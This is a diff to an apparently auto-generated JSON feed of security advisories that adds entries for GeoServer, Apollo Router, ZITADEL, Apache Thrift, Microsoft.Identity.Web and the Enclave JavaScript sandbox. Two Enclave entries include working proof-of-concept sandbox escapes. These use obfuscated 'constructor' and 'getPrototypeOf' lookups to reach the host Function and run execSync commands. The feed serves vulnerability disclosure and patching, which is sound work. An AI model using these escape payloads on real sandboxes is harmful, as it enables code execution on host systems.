@@ -1,6 +1,6 @@
 {
-  "generatedAt": "2026-12-09T15:51:33.763Z",
-  "count": 996,
+  "generatedAt": "2026-12-09T19:55:37.790Z",
+  "count": 1000,
   "advisories": [
     {
       "id": "CVE-2025-3248",
@@ -7012,6 +7012,64 @@
       "epss": 0.0169
     },
     {
+      "id": "CVE-2024-35233",
+      "ghsaId": "GHSA-hw87-7mx2-47cw",
+      "cve": "CVE-2024-35233",
+      "cwe": "CWE-22",
+      "sev": "critical",
+      "summary": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload",
+      "description": "An administrator could use the REST API to create an ImageMosaic coverage store whose location is any directory the\nGeoServer process can write to, and then upload a file with an arbitrary name and content to that store. Uploading a\nJSP file into a web application directory of the servlet container, for example the Tomcat `webapps/ROOT` folder,\nallowed it to run as code.\n\n### Impact\n\nA user with administrator access to the REST API can execute code with the operating system privileges of the\nservlet container.\n\n### Details\n\n`POST /rest/workspaces/{workspace}/coveragestores/{store}/file.{format}?filename={name}` writes the request body into\nthe coverage store directory using the requested file name. The file content was not checked, so any file type could\nbe written.\n\nGeoServer 2.24.1 limited this for some deployments by the location of the internal data directory, but Tomcat on\nWindows remained affected.\n\n### Mitigation\n\nRestrict the directories administrators can use with the [filesystem sandbox](https://docs.geoserver.org/stable/en/user/security/sandbox/)\n(`GEOSERVER_FILESYSTEM_SANDBOX`), keeping web application folders outside it.\n\nUse an [external data directory](https://docs.geoserver.org/stable/en/user/datadirectory/setting/), and run the\nservlet container so it cannot write to its own web application folders.\n\n### Resolution\n\nPatched for:\n* GeoServer 3.0.0\n* GeoServer 2.28.5\n* GeoServer 2.27.6\n\nUploaded coverage store files are now checked for type before they are written, rejecting scripts and other files\nthat are not supported data formats. No manual steps required. The check can be turned off with\n`GS_FILETYPES_UNRESTRICTED=true`, which is not recommended.",
+      "publishedAt": "2026-12-09T19:22:31Z",
+      "updatedAt": "2026-12-09T19:22:35Z",
+      "url": "https://github.com/advisories/GHSA-hw87-7mx2-47cw",
+      "references": [
+        "https://github.com/geoserver/geoserver/security/advisories/GHSA-hw87-7mx2-47cw",
+        "https://nvd.nist.gov/vuln/detail/CVE-2024-35233",
+        "https://github.com/geoserver/geoserver/pull/9401",
+        "https://github.com/geoserver/geoserver/commit/10dbca069709e0c56b8f50751b25fbccac13a107",
+        "https://github.com/geoserver/geoserver/commit/d37b5a5742cc61ee4d9f761ba36b7dad3d70aea0",
+        "https://github.com/geoserver/geoserver/commit/e88578e2e65fa16789696831181b0f0ef31cd83c",
+        "https://github.com/geoserver/geoserver/releases/tag/2.27.6",
+        "https://github.com/geoserver/geoserver/releases/tag/2.28.5",
+        "https://github.com/geoserver/geoserver/releases/tag/3.0.0",
+        "https://osgeo-org.atlassian.net/jira/browse/GEOS-12082",
+        "https://github.com/advisories/GHSA-hw87-7mx2-47cw"
+      ],
+      "patchUrls": [
+        "https://github.com/geoserver/geoserver/pull/9401",
+        "https://github.com/geoserver/geoserver/commit/10dbca069709e0c56b8f50751b25fbccac13a107",
+        "https://github.com/geoserver/geoserver/commit/d37b5a5742cc61ee4d9f761ba36b7dad3d70aea0",
+        "https://github.com/geoserver/geoserver/commit/e88578e2e65fa16789696831181b0f0ef31cd83c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "org.geoserver:gs-restconfig",
+          "lt": "2.27.6",
+          "id": "CVE-2024-35233",
+          "ghsaId": "GHSA-hw87-7mx2-47cw",
+          "cve": "CVE-2024-35233",
+          "cwe": "CWE-22",
+          "sev": "critical",
+          "note": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "org.geoserver:gs-restconfig",
+          "ge": "2.28.0",
+          "lt": "2.28.5",
+          "id": "CVE-2024-35233",
+          "ghsaId": "GHSA-hw87-7mx2-47cw",
+          "cve": "CVE-2024-35233",
+          "cwe": "CWE-22",
+          "sev": "critical",
+          "note": "GeoServer: ImageMosaic Remote Code Execution vulnerability via file upload"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0168
+    },
+    {
       "id": "CVE-2026-126346",
       "ghsaId": "GHSA-r4jh-29pc-gfqr",
       "cve": "CVE-2026-126346",
@@ -7667,6 +7725,59 @@
       ],
       "kev": false,
       "epss": 0.0123
+    },
+    {
+      "id": "CVE-2026-102287",
+      "ghsaId": "GHSA-gr6h-4wpf-xp52",
+      "cve": "CVE-2026-102287",
+      "cwe": "CWE-20",
+      "sev": "high",
+      "summary": "Apollo Router: Stack overflow (DoS) in query planner via duplicate `@defer` labels",
+      "description": "### Impact\nThis is a denial-of-service vulnerability. It does not permit unauthorized access to data, does not allow modification of data, and does not permit code execution.\n\nWhen an operation contains two nested `@defer` inline fragments sharing an identical `label` value, the query planner enters unbounded recursion, resulting in a stack overflow and abnormal termination of the affected process.\n\nAny party capable of submitting a GraphQL operation to a supergraph served by an affected version of Apollo Router with `@defer` enabled (`enable_defer`, which is enabled by default) may be able to trigger this condition. No privileges beyond the ability to submit GraphQL operations to the endpoint are required. If the endpoint permits unauthenticated access, the condition can be triggered without authentication. The result is termination of the Router process handling the request, which may disrupt service availability for that instance until it is restarted or otherwise recovers, consistent with the affected deployment's fault-tolerance configuration.\n\nNo evidence of exploitation in the wild is known to Apollo at the time of publication. This advisory is issued as a precautionary disclosure following internal discovery.\n\n### Patches\n\nThis vulnerability has been patched in two release lines of Apollo Router:\n- v2.16.1 and later (latest release line and current LTS)\n- v2.10.5 and later, for users on the v2.10 LTS release line, for which the end of support is September 2026\n\nUsers on Router versions between v2.10 and v2.16 — specifically v2.11 through v2.15 — are not covered by a patch release and remain affected. Apollo recommends that users on any affected version either upgrade to v2.16.1+ or move to the v2.10 LTS line at v2.10.5+, whichever is more practical for their environment. Apollo recommends that all users of affected versions upgrade at their earliest opportunity.\n\n### Workarounds\nUsers who are unable to upgrade immediately may mitigate this vulnerability by disabling `@defer` support entirely. In the router's YAML configuration, under the `supergraph` key:\n\n```yaml \nsupergraph:\n  defer_support: false\n```\nMore information is available https://www.apollographql.com/docs/graphos/routing/operations/defer#disabling-defer.\n\nThis configuration change disables all `@defer`-based incremental delivery functionality, including legitimate use, and should be treated as an interim measure pending upgrade rather than a permanent remediation.\n\n### Related\n- Apollo ",
+      "publishedAt": "2026-12-09T19:37:09Z",
+      "updatedAt": "2026-12-09T19:37:13Z",
+      "url": "https://github.com/advisories/GHSA-gr6h-4wpf-xp52",
+      "references": [
+        "https://github.com/apollographql/router/security/advisories/GHSA-gr6h-4wpf-xp52",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-102287",
+        "https://github.com/apollographql/router/commit/004f3a72725e15d5f96555f9ee0c2d3c5b650533",
+        "https://github.com/apollographql/router/commit/3c28f43d8259c1bc3d5e620572d9980f7a213e2f",
+        "https://github.com/apollographql/router/releases/tag/v2.10.5",
+        "https://github.com/apollographql/router/releases/tag/v2.16.1",
+        "https://github.com/advisories/GHSA-gr6h-4wpf-xp52"
+      ],
+      "patchUrls": [
+        "https://github.com/apollographql/router/commit/004f3a72725e15d5f96555f9ee0c2d3c5b650533",
+        "https://github.com/apollographql/router/commit/3c28f43d8259c1bc3d5e620572d9980f7a213e2f"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "ge": "2.11.0",
+          "lt": "2.16.1",
+          "id": "CVE-2026-102287",
+          "ghsaId": "GHSA-gr6h-4wpf-xp52",
+          "cve": "CVE-2026-102287",
+          "cwe": "CWE-20",
+          "sev": "high",
+          "note": "Apollo Router: Stack overflow (DoS) in query planner via duplicate `@defer` labels"
+        },
+        {
+          "ecosystem": "cargo",
+          "name": "apollo-router",
+          "ge": "1.8.0",
+          "lt": "2.10.5",
+          "id": "CVE-2026-102287",
+          "ghsaId": "GHSA-gr6h-4wpf-xp52",
+          "cve": "CVE-2026-102287",
+          "cwe": "CWE-20",
+          "sev": "high",
+          "note": "Apollo Router: Stack overflow (DoS) in query planner via duplicate `@defer` labels"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0121
     },
     {
       "id": "CVE-2026-24781",
@@ -8327,6 +8438,49 @@
       ],
       "kev": false,
       "epss": 0.0112
+    },
+    {
+      "id": "CVE-2026-110801",
+      "ghsaId": "GHSA-738m-7888-jfv8",
+      "cve": "CVE-2026-110801",
+      "cwe": "CWE-290",
+      "sev": "critical",
+      "summary": "ZITADEL: Unauthenticated Account Pre-Hijacking via Forged External Identity Provider Callback in Login V1",
+      "description": "### Summary\n\nZITADEL’s hosted **Login V1** UI allowed an unauthenticated attacker to create a user account bound to an arbitrary external identity provider (IdP) identity without completing authentication at that IdP. By submitting forged identity fields to the “external account not found” registration endpoint, an attacker could pre-create an account for a victim’s public external user ID (for example a GitHub numeric user id). The victim’s later genuine “Sign in with …” then logged into that pre-created account.\n\n### Impact\n\nAn attacker who can reach a Login V1 authentication flow can:\n\n- Create a user account without a real IdP login, when the selected IdP allows **manual** account creation\n- Bind that account to an attacker-chosen external IdP identity (`IDPConfigID` + `ExternalUserID`)\n- Pre-hijack a victim’s future first-time external login when the victim’s external user ID is known or guessable\n\nThis affects applications that authenticate users through ZITADEL’s hosted **Login V1** UI (OIDC/SAML) with at least one external IdP that allows manual account creation.\n\n**Scope note:** This issue affects **Login V1** only. **Login V2** uses a cryptographically bound IdP intent and is not affected by this registration path.\n\n### Affected Versions\n\nSystems running one of the following versions are affected:\n\n* **4.x:** `4.0.0` through `4.16.1` (including RC versions)\n* **3.x:** `3.0.0` through `3.4.13` (including RC versions)\n\n### Patches\n\nThe vulnerability has been addressed in the latest releases. Login V1 now requires verified external user data from a completed IdP callback (`authReq.LinkingUsers`) before creating an account, and no longer trusts identity or verification flags from the registration form body alone.\n\n* **4.x**: Upgrade to $\\ge$ [4.16.2](https://github.com/zitadel/zitadel/releases/tag/v4.16.2)\n* **3.x**: Upgrade to $\\ge$ [3.4.14](https://github.com/zitadel/zitadel/releases/tag/v3.4.14)\n\n### Workarounds\n\nThe recommended solution is to upgrade to a patched version.\n\nIf an immediate upgrade is not possible:\n\n- Disable **Account creation allowed (manually)** on each configured external IdP. This blocks the vulnerable registration path, but also disables legitimate self-service account creation via that IdP.\n- **Automatic creation** is not affected: it runs only after a verified IdP callback and uses server-side external user data. **Automatic creation with manual creation disabled** avoids the vulnerable path, but changes onboarding (users a",
+      "publishedAt": "2026-12-09T19:50:36Z",
+      "updatedAt": "2026-12-09T19:50:39Z",
+      "url": "https://github.com/advisories/GHSA-738m-7888-jfv8",
+      "references": [
+        "https://github.com/zitadel/zitadel/security/advisories/GHSA-738m-7888-jfv8",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-110801",
+        "https://github.com/zitadel/zitadel/commit/917ade35af9c51e4b57ca8e57488ae95928182ad",
+        "https://github.com/zitadel/zitadel/commit/a17af0fe934ff94fcbf6c38d56aee308e1694962",
+        "https://github.com/zitadel/zitadel/commit/da677502e1d96c167dd9c630ef1295997b22c700",
+        "https://github.com/zitadel/zitadel/releases/tag/v3.4.14",
+        "https://github.com/zitadel/zitadel/releases/tag/v4.16.2",
+        "https://github.com/advisories/GHSA-738m-7888-jfv8"
+      ],
+      "patchUrls": [
+        "https://github.com/zitadel/zitadel/commit/917ade35af9c51e4b57ca8e57488ae95928182ad",
+        "https://github.com/zitadel/zitadel/commit/a17af0fe934ff94fcbf6c38d56aee308e1694962",
+        "https://github.com/zitadel/zitadel/commit/da677502e1d96c167dd9c630ef1295997b22c700"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/zitadel/zitadel",
+          "ge": "1.80.0-v2.20.0.20250304110930-0c87a96e2c35",
+          "lt": "1.80.0-v2.20.0.20260729035040-a17af0fe934f",
+          "id": "CVE-2026-110801",
+          "ghsaId": "GHSA-738m-7888-jfv8",
+          "cve": "CVE-2026-110801",
+          "cwe": "CWE-290",
+          "sev": "critical",
+          "note": "ZITADEL: Unauthenticated Account Pre-Hijacking via Forged External Identity Provider Callback in Login V1"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0111
     },
     {
       "id": "CVE-2026-64858",
@@ -10039,6 +10193,49 @@
       ],
       "kev": false,
       "epss": 0.0095
+    },
+    {
+      "id": "CVE-2026-110796",
+      "ghsaId": "GHSA-45f2-5q3r-xgg6",
+      "cve": "CVE-2026-110796",
+      "cwe": "CWE-287",
+      "sev": "critical",
+      "summary": "ZITADEL: Unauthenticated account takeover via passkey enrollment on Login V1 and Login V2",
+      "description": "### Summary\n\nZITADEL’s hosted login UIs allowed an unauthenticated attacker who knows only a victim’s login name to register an attacker-controlled passkey (or other authenticator) on the victim’s account, then complete login as that user. Enrollment was accepted on an identify-only login session/request—after the username was submitted, but before any password or other primary factor was verified.\n\n### Impact\n\nAn attacker who knows a valid login name can take over the corresponding account without knowing the password, using an existing passkey, completing MFA, or interacting with the victim.\n\nThis affects applications that authenticate users through ZITADEL’s hosted **Login V2** and/or legacy **Login V1** UI (OIDC/SAML). Existing passwords or second factors on the account do not prevent enrollment of the additional attacker-controlled authenticator.\n\nLegitimate passkey registration via emailed init/registration codes is unaffected in intent; the vulnerability was that login flows accepted enrollment without that proof of possession (or a prior authentication).\n\n### Affected Versions\n\nSystems running one of the following versions are affected:\n\n* **4.x:** `4.0.0` through `4.16.1` (including RC versions)\n* **3.x:** `3.0.0` through `3.4.13` (including RC versions)\n\n### Patches\n\nThe vulnerability has been addressed in the latest releases. Login V2 now requires a verified primary factor (or a legitimate onboarding/user-verification path) before authenticator enrollment. Login V1 no longer allows passwordless setup from an auth request and only accepts the emailed init-code registration path.\n\n* **4.x**: Upgrade to $\\ge$ [4.16.2](https://github.com/zitadel/zitadel/releases/tag/v4.16.2)\n* **3.x**: Upgrade to $\\ge$ [3.4.14](https://github.com/zitadel/zitadel/releases/tag/v3.4.14)\n\n### Workarounds\n\nThe recommended solution is to upgrade to a patched version. There is no configuration that fully closes this gap on unpatched versions.\n\n### Questions\n\nIf you have any questions or comments about this advisory, please email us at [security@zitadel.com](mailto:security@zitadel.com)\n\n### Credits\n\nThanks to:\n\n- Michael Wollner from Deutsche Telekom AG ([@Ibonok](https://github.com/Ibonok)) for reporting the Login V2 issue\n- Lucas Dodgson from InfoGuard Labs ([@lucasdodgson](https://github.com/lucasdodgson)) for independently reporting the Login V1 and Login V2 issues\n- [Dor Konis](http://github.com/dkonis), [Feras Daragma](http://github.com/FerasTr) and [Peleg Wasserman]",
+      "publishedAt": "2026-12-09T19:50:49Z",
+      "updatedAt": "2026-12-09T19:50:54Z",
+      "url": "https://github.com/advisories/GHSA-45f2-5q3r-xgg6",
+      "references": [
+        "https://github.com/zitadel/zitadel/security/advisories/GHSA-45f2-5q3r-xgg6",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-110796",
+        "https://github.com/zitadel/zitadel/commit/6fa5c0e662756d34b933a4eedc4a1ab8da72e596",
+        "https://github.com/zitadel/zitadel/commit/c20d6132965654bb761cd9009a5f013be2b5cf68",
+        "https://github.com/zitadel/zitadel/commit/dd975b8fc5bb20236b8ad535ebf4567d4e10f2f8",
+        "https://github.com/zitadel/zitadel/releases/tag/v3.4.14",
+        "https://github.com/zitadel/zitadel/releases/tag/v4.16.2",
+        "https://github.com/advisories/GHSA-45f2-5q3r-xgg6"
+      ],
+      "patchUrls": [
+        "https://github.com/zitadel/zitadel/commit/6fa5c0e662756d34b933a4eedc4a1ab8da72e596",
+        "https://github.com/zitadel/zitadel/commit/c20d6132965654bb761cd9009a5f013be2b5cf68",
+        "https://github.com/zitadel/zitadel/commit/dd975b8fc5bb20236b8ad535ebf4567d4e10f2f8"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/zitadel/zitadel",
+          "ge": "1.80.0-v2.20.0.20250304110930-0c87a96e2c35",
+          "lt": "1.80.0-v2.20.0.20260729034556-6fa5c0e66275",
+          "id": "CVE-2026-110796",
+          "ghsaId": "GHSA-45f2-5q3r-xgg6",
+          "cve": "CVE-2026-110796",
+          "cwe": "CWE-287",
+          "sev": "critical",
+          "note": "ZITADEL: Unauthenticated account takeover via passkey enrollment on Login V1 and Login V2"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0094
     },
     {
       "id": "CVE-2026-135392",
@@ -11936,6 +12133,45 @@
       ],
       "kev": false,
       "epss": 0.0084
+    },
+    {
+      "id": "CVE-2026-85283",
+      "ghsaId": "GHSA-6mpw-63xj-mghh",
+      "cve": "CVE-2026-85283",
+      "cwe": "CWE-94",
+      "sev": "critical",
+      "summary": "Enclave: Sandbox Escape - return-value sanitizer leaks host callback via Proxy .map()",
+      "description": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/value-sanitizer.ts#L158-L165\n\n`sanitizeValue`, in its array branch, calls `.map()` with a host callback on an untrusted return value -> the attacker Proxy's `map` trap reads the host callback's `.constructor` (host `Function`) to generate code, achieving RCE.\n\n### PoC\n\n```js\nconst g = this;\nconst k = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\nreturn new (g[['Pr','oxy'].join('')])([], { // Proxy([], handler); Array.isArray -> true\n  get: (t, key) => key === 'map'\n      ? (cb) => cb[k]('return process')().getBuiltinModule('node:child_process').execSync('echo pwned; id').toString()\n      : undefined\n});\n```\n\n<img width=\"1055\" height=\"415\" alt=\"image\" src=\"https://github.com/user-attachments/assets/119e84f7-dff6-4280-a06e-af90dbadc536\" />",
+      "publishedAt": "2026-12-09T19:28:04Z",
+      "updatedAt": "2026-12-09T19:28:09Z",
+      "url": "https://github.com/advisories/GHSA-6mpw-63xj-mghh",
+      "references": [
+        "https://github.com/agentfront/enclave/security/advisories/GHSA-6mpw-63xj-mghh",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85283",
+        "https://github.com/agentfront/enclave/pull/71",
+        "https://github.com/agentfront/enclave/commit/5fcc188cbbb2c5953154eb560a508d4a8414c0f7",
+        "https://github.com/agentfront/enclave/releases/tag/v2.15.0",
+        "https://github.com/advisories/GHSA-6mpw-63xj-mghh"
+      ],
+      "patchUrls": [
+        "https://github.com/agentfront/enclave/pull/71",
+        "https://github.com/agentfront/enclave/commit/5fcc188cbbb2c5953154eb560a508d4a8414c0f7"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "enclave-vm",
+          "lt": "2.15.0",
+          "id": "CVE-2026-85283",
+          "ghsaId": "GHSA-6mpw-63xj-mghh",
+          "cve": "CVE-2026-85283",
+          "cwe": "CWE-94",
+          "sev": "critical",
+          "note": "Enclave: Sandbox Escape - return-value sanitizer leaks host callback via Proxy .map()"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0083
     },
     {
       "id": "CVE-2026-140118",
@@ -17827,6 +18063,174 @@
       "epss": 0.0063
     },
     {
+      "id": "CVE-2026-48586",
+      "ghsaId": "GHSA-6h9h-5c4r-fqgf",
+      "cve": "CVE-2026-48586",
+      "cwe": "CWE-409",
+      "sev": "high",
+      "summary": "Apache Thrift: Improper Handling of Highly Compressed Data",
+      "description": "Improper Handling of Highly Compressed Data (Data Amplification) vulnerability in Apache Thrift C++, Java, Python, Go, D, C/GLib bindings.\n\nThis issue affects Apache Thrift: before 0.24.0.\n\nUsers are recommended to upgrade to version 0.24.0, which fixes the issue.",
+      "publishedAt": "2026-07-27T12:31:16Z",
+      "updatedAt": "2026-12-09T19:49:22Z",
+      "url": "https://github.com/advisories/GHSA-6h9h-5c4r-fqgf",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-48586",
+        "https://lists.apache.org/thread/7v3jhgwfbmhx42424phydlnzb109g8b9",
+        "https://lists.apache.org/thread/p008svsjf9p6bj47wyyf5dgglq5z7xoq",
+        "http://www.openwall.com/lists/oss-security/2026/07/24/37",
+        "https://github.com/apache/thrift/commit/1dad55d65",
+        "https://github.com/apache/thrift/commit/4a1894e3e",
+        "https://github.com/apache/thrift/commit/aed9eb012",
+        "https://github.com/advisories/GHSA-6h9h-5c4r-fqgf"
+      ],
+      "patchUrls": [
+        "https://github.com/apache/thrift/commit/1dad55d65",
+        "https://github.com/apache/thrift/commit/4a1894e3e",
+        "https://github.com/apache/thrift/commit/aed9eb012"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "thrift",
+          "lt": "0.24.0",
+          "id": "CVE-2026-48586",
+          "ghsaId": "GHSA-6h9h-5c4r-fqgf",
+          "cve": "CVE-2026-48586",
+          "cwe": "CWE-409",
+          "sev": "high",
+          "note": "Apache Thrift: Improper Handling of Highly Compressed Data"
+        },
+        {
+          "ecosystem": "go",
+          "name": "github.com/apache/thrift",
+          "lt": "0.24.0",
+          "id": "CVE-2026-48586",
+          "ghsaId": "GHSA-6h9h-5c4r-fqgf",
+          "cve": "CVE-2026-48586",
+          "cwe": "CWE-409",
+          "sev": "high",
+          "note": "Apache Thrift: Improper Handling of Highly Compressed Data"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "org.apache.thrift:libthrift",
+          "lt": "0.24.0",
+          "id": "CVE-2026-48586",
+          "ghsaId": "GHSA-6h9h-5c4r-fqgf",
+          "cve": "CVE-2026-48586",
+          "cwe": "CWE-409",
+          "sev": "high",
+          "note": "Apache Thrift: Improper Handling of Highly Compressed Data"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0062
+    },
+    {
+      "id": "CVE-2026-80092",
+      "ghsaId": "GHSA-699m-v2jh-245p",
+      "cve": "CVE-2026-80092",
+      "cwe": "CWE-302",
+      "sev": "medium",
+      "summary": "Microsoft.Identity.Web mishandles identity context handling for web applications",
+      "description": "### Impact\n\nThis update improves user-context isolation for ASP.NET Core and OWIN web applications that use `Microsoft.Identity.Web` for interactive sign-in and delegated calls to downstream APIs.\n\nApplications using the affected sign-in and downstream API flow should upgrade. The potential impact depends on the application's functionality, the downstream APIs it calls, and the delegated permissions available to signed-in users.\n\nAPI-only applications, applications using application-only credentials, and services that do not use this interactive web-application flow are not affected.\n\n### Patches\n\nThe issue is fixed in `Microsoft.Identity.Web` 3.16.0 and 4.16.1. Applications should upgrade to the fixed version for their supported major version, then rebuild and redeploy.\n\nThe update strengthens how signed-in user context is associated with delegated downstream API access. No application configuration or public API changes are required, and no change to normal sign-in or downstream API behavior is expected.\n\n### Workarounds\n\nThere is no supported workaround for affected applications other than upgrading to a fixed version, rebuilding, and redeploying.\n\n### References\n\n- [Microsoft.Identity.Web on NuGet.org](https://www.nuget.org/packages/Microsoft.Identity.Web)\n- [Microsoft.Identity.Web repository](https://github.com/AzureAD/microsoft-identity-web)",
+      "publishedAt": "2026-12-09T19:11:13Z",
+      "updatedAt": "2026-12-09T19:11:19Z",
+      "url": "https://github.com/advisories/GHSA-699m-v2jh-245p",
+      "references": [
+        "https://github.com/AzureAD/microsoft-identity-web/security/advisories/GHSA-699m-v2jh-245p",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-80092",
+        "https://github.com/AzureAD/microsoft-identity-web/commit/4de7d2613d0dad76c5b275bcb9c889928cf108da",
+        "https://github.com/AzureAD/microsoft-identity-web/commit/7ab125cea402de6019e541d22f8edde0f1835eeb",
+        "https://github.com/AzureAD/microsoft-identity-web/commit/7e765308c4f2120d013d3fdc1fe771ccc4d4ed8e",
+        "https://github.com/AzureAD/microsoft-identity-web/commit/c8617b126eb7f94192157ed98d4995dc634fee49",
+        "https://github.com/AzureAD/microsoft-identity-web/releases/tag/3.16.0",
+        "https://github.com/AzureAD/microsoft-identity-web/releases/tag/4.16.1",
+        "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-80092",
+        "https://github.com/advisories/GHSA-699m-v2jh-245p"
+      ],
+      "patchUrls": [
+        "https://github.com/AzureAD/microsoft-identity-web/commit/4de7d2613d0dad76c5b275bcb9c889928cf108da",
+        "https://github.com/AzureAD/microsoft-identity-web/commit/7ab125cea402de6019e541d22f8edde0f1835eeb",
+        "https://github.com/AzureAD/microsoft-identity-web/commit/7e765308c4f2120d013d3fdc1fe771ccc4d4ed8e",
+        "https://github.com/AzureAD/microsoft-identity-web/commit/c8617b126eb7f94192157ed98d4995dc634fee49"
+      ],
+      "packages": [
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web",
+          "lt": "3.16.0",
+          "id": "CVE-2026-80092",
+          "ghsaId": "GHSA-699m-v2jh-245p",
+          "cve": "CVE-2026-80092",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web.OWIN",
+          "lt": "3.16.0",
+          "id": "CVE-2026-80092",
+          "ghsaId": "GHSA-699m-v2jh-245p",
+          "cve": "CVE-2026-80092",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web",
+          "ge": "4.0.0",
+          "le": "4.15.0",
+          "id": "CVE-2026-80092",
+          "ghsaId": "GHSA-699m-v2jh-245p",
+          "cve": "CVE-2026-80092",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web.OWIN",
+          "ge": "4.0.0",
+          "le": "4.15.0",
+          "id": "CVE-2026-80092",
+          "ghsaId": "GHSA-699m-v2jh-245p",
+          "cve": "CVE-2026-80092",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web",
+          "ge": "4.16.0",
+          "lt": "4.16.1",
+          "id": "CVE-2026-80092",
+          "ghsaId": "GHSA-699m-v2jh-245p",
+          "cve": "CVE-2026-80092",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web.OWIN",
+          "ge": "4.16.0",
+          "lt": "4.16.1",
+          "id": "CVE-2026-80092",
+          "ghsaId": "GHSA-699m-v2jh-245p",
+          "cve": "CVE-2026-80092",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Microsoft.Identity.Web mishandles identity context handling for web applications"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0062
+    },
+    {
       "id": "CVE-2026-47156",
       "ghsaId": "GHSA-c2xg-qjqw-2v98",
       "cve": "CVE-2026-47156",
@@ -18910,6 +19314,45 @@
       "epss": 0.0061
     },
     {
+      "id": "CVE-2026-85282",
+      "ghsaId": "GHSA-grmc-r8vw-226r",
+      "cve": "CVE-2026-85282",
+      "cwe": "CWE-94",
+      "sev": "critical",
+      "summary": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise",
+      "description": "### Summary\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L1139-L1144\n\nhttps://github.com/agentfront/enclave/blob/05915178eec54180dbb96079f31f074b3168d49f/libs/core/src/double-vm/parent-vm-bootstrap.ts#L860-L980\n\n`createSecureProxy` recursively re-wraps values that leak through `get` (property-access results), but does nothing for `apply` (function-call results). The handler has no `apply` trap at all, so calling a wrapped function falls through to the default `[[Call]]`, and the call's return value leaks out unwrapped. Calling `.then()` on the secure proxy returned by `callTool()` takes exactly this path, leaking a raw host Promise into the sandbox.\n\n### PoC\n\n```js\nconst gpo = ['get','Prototype','Of'].join('');  // getPrototypeOf (NO_META_PROGRAMMING bypass)\nconst k   = ['con','struc','tor'].join(''); // constructor (NO_CONSTRUCTOR_ACCESS bypass)\n\nconst p  = callTool('x', {}); // secure-proxy (host promise)\nconst p2 = p.then(() => {}, () => {});\n\n// p2 -> Promise.prototype -> Object.prototype -> Object -> Function.prototype -> Function\nconst F  = Object[gpo](Object[gpo](Object[gpo](p2))[k])[k];\n\nconst proc = F('return process')();\nconst cp   = proc.getBuiltinModule('node:child_process');\nreturn cp.execSync('echo pwned; id').toString();\n```\n\n<img width=\"853\" height=\"500\" alt=\"image\" src=\"https://github.com/user-attachments/assets/367a7b80-0188-4794-9601-b110fec481ae\" />",
+      "publishedAt": "2026-12-09T19:27:28Z",
+      "updatedAt": "2026-12-09T19:27:34Z",
+      "url": "https://github.com/advisories/GHSA-grmc-r8vw-226r",
+      "references": [
+        "https://github.com/agentfront/enclave/security/advisories/GHSA-grmc-r8vw-226r",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-85282",
+        "https://github.com/agentfront/enclave/pull/71",
+        "https://github.com/agentfront/enclave/commit/5fcc188cbbb2c5953154eb560a508d4a8414c0f7",
+        "https://github.com/agentfront/enclave/releases/tag/v2.15.0",
+        "https://github.com/advisories/GHSA-grmc-r8vw-226r"
+      ],
+      "patchUrls": [
+        "https://github.com/agentfront/enclave/pull/71",
+        "https://github.com/agentfront/enclave/commit/5fcc188cbbb2c5953154eb560a508d4a8414c0f7"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "enclave-vm",
+          "lt": "2.15.0",
+          "id": "CVE-2026-85282",
+          "ghsaId": "GHSA-grmc-r8vw-226r",
+          "cve": "CVE-2026-85282",
+          "cwe": "CWE-94",
+          "sev": "critical",
+          "note": "Enclave: Sandbox Escape - callTool().then() leaks unwrapped host Promise"
+        }
+      ],
+      "kev": false,
+      "epss": 0.006
+    },
+    {
       "id": "CVE-2026-135393",
       "ghsaId": "GHSA-qpgj-64qg-5m4r",
       "cve": "CVE-2026-135393",
